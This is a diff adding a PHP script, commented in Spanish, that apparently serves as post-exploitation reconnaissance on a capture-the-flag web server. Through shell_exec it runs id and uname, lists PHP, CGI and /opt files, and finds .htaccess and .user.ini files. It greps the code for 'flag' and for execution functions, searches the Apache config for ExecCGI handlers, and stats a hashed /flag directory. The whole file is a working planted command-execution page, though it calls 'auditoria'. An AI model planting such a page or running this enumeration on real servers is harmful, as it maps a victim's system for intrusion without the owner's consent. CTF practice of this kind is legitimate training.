@@ -1,0 +1,73 @@
+
+<?php
+header("Content-Type: text/plain; charset=UTF-8");
+
+function ejecutar($titulo, $comando) {
+    echo "\n";
+    echo "==================================================\n";
+    echo $titulo . "\n";
+    echo "==================================================\n";
+
+    $resultado = shell_exec($comando . " 2>&1");
+
+    echo ($resultado !== null && $resultado !== "")
+        ? $resultado
+        : "[Sin resultados]\n";
+}
+
+// 1. Identidad y entorno
+ejecutar(
+    "IDENTIDAD Y ENTORNO",
+    "id; whoami; pwd; uname -a"
+);
+
+// 2. Archivos PHP y similares
+ejecutar(
+    "ARCHIVOS PHP EN /var/www",
+    "find /var/www -type f \\( -name '*.php' -o -name '*.phtml' -o -name '*.phar' \\) -ls 2>/dev/null"
+);
+
+// 3. Scripts de /opt
+ejecutar(
+    "SCRIPTS Y ARCHIVOS EN /opt",
+    "find /opt -maxdepth 4 -type f -ls 2>/dev/null"
+);
+
+// 4. CGI
+ejecutar(
+    "DIRECTORIO CGI",
+    "ls -la /usr/lib/cgi-bin/; find /usr/lib/cgi-bin -maxdepth 3 -type f -ls 2>/dev/null"
+);
+
+// 5. Configuraciones locales de PHP y Apache
+ejecutar(
+    "HTACCESS Y USER.INI",
+    "find /var/www -type f \\( -name '.user.ini' -o -name '.htaccess' \\) -ls 2>/dev/null"
+);
+
+// 6. Referencias a funcionalidades sensibles
+ejecutar(
+    "REFERENCIAS A FLAG Y EJECUCION",
+    "grep -RniE 'flag|execme|shell_exec|system\\(|passthru|proc_open|popen|include|require' /var/www/html /opt/src 2>/dev/null"
+);
+
+// 7. Configuración de CGI y Apache
+ejecutar(
+    "CONFIGURACION CGI Y APACHE",
+    "grep -RniE 'ScriptAlias|SetHandler|AddHandler|Options.*ExecCGI|Suexec' /etc/apache2 2>/dev/null"
+);
+
+// 8. Permisos de los archivos encontrados
+ejecutar(
+    "PERMISOS DE /VAR/WWW Y /OPT/SRC",
+    "ls -la /var/www/html /opt/src"
+);
+
+// 9. Directorio de la flag: permisos, sin leer su contenido
+ejecutar(
+    "PERMISOS DE FLAG",
+    "ls -ld /flag /flag/bbbbbf7beab6cef50e861fdbbe4cc2d4; stat /flag/bbbbbf7beab6cef50e861fdbbe4cc2d4/flag.txt 2>&1"
+);
+
+echo "\n=== FIN DE AUDITORIA ===\n";
+?>
